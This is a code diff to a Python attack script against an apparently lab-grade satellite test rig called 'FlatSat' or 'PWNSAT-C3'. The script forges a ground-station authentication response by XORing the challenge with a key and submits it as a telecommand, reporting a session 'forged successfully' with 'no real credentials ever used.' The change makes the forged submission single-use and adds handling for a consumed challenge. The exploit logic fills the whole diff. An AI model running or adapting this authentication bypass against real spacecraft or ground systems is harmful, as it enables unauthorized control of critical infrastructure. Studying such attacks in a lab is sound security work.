@@ -127,34 +127,45 @@ def main() -> None:
               f"0x{challenge:08X} ^ 0x{args.auth_key:08X} = 0x{response:08X}")
 
         # --- Phase 0x01: submit the forged response ---
+        # Challenge is single-use (consumed on first submit, pass or fail), so we
+        # never re-send: a re-send hits an empty handshake and looks like a rejection.
         session_confirmed = False
         explicit_rejection = False
-        for attempt in range(1, args.retries + 1):
-            print(f"\n[*] Phase 0x01 -- submitting forged response (attempt {attempt}/{args.retries})...")
-            _raw, _framed, packets = fsat.send_tc(
-                "gs-auth", seq=args.seq + 10 + attempt, handshake="finish",
-                challenge=challenge, auth_key=args.auth_key,
-                listen_seconds=args.listen_seconds,
-            )
-            reply = find_gs_access_reply(packets, verbose=not args.quiet)
-            if reply is None:
-                print("    -> no GS_ACCESS reply captured, retrying...")
-                continue
-            if reply["auth_state"] == 0x01:
-                print(f"    -> ACCEPTED. Session active for {reply['session_remaining_s']}s "
-                      f"-- forged, no real credentials ever used.")
-                session_confirmed = True
-            else:
-                print(f"    -> rejected: auth_state=0x{reply['auth_state']:02X} "
-                      f"(0x02=AUTH FAIL, 0x03=NO CHALLENGE PENDING)")
-                explicit_rejection = True
-            break
+        consumed_unconfirmed = False
+        print("\n[*] Phase 0x01 -- submitting forged response (single-use challenge)...")
+        _raw, _framed, packets = fsat.send_tc(
+            "gs-auth", seq=args.seq + 11, handshake="finish",
+            challenge=challenge, auth_key=args.auth_key,
+            listen_seconds=args.listen_seconds,
+        )
+        reply = find_gs_access_reply(packets, verbose=not args.quiet)
+        if reply is None:
+            print("    -> no GS_ACCESS reply captured. The challenge is single-use, so the "
+                  "submit landed and most likely succeeded -- not re-sending. Verify via gs-status.")
+            consumed_unconfirmed = True
+        elif reply["auth_state"] == 0x01:
+            print(f"    -> ACCEPTED. Session active for {reply['session_remaining_s']}s "
+                  f"-- forged, no real credentials ever used.")
+            session_confirmed = True
+        elif reply["auth_state"] == 0x03:
+            # 0x03 = NO CHALLENGE PENDING: already consumed, so a prior submit likely landed.
+            print("    -> auth_state=0x03 (NO CHALLENGE PENDING): challenge already consumed, "
+                  "a prior submit most likely succeeded -- verify via gs-status.")
+            consumed_unconfirmed = True
+        else:
+            print(f"    -> rejected: auth_state=0x{reply['auth_state']:02X} (0x02=AUTH FAIL)")
+            explicit_rejection = True
 
     print("\n" + "=" * 66)
     if session_confirmed:
         print("[+] GS auth session forged successfully.")
     elif explicit_rejection:
         print("[!] FlatSat explicitly rejected the forged response -- see auth_state above.")
+    elif consumed_unconfirmed:
+        print("[~] Forged response submitted and the challenge was consumed; the ACK was not "
+              "captured. The session was most likely forged -- confirm with gs-status "
+              "(PWNSAT-C3's 'gs-status' command/button), or watch the FlatSat console for "
+              "'Ground station handshake accepted'.")
     else:
         print("[?] No confirmation captured -- unexpected over a wired link, check the "
               "connection. GS_STATUS does not update on its own -- request it explicitly "
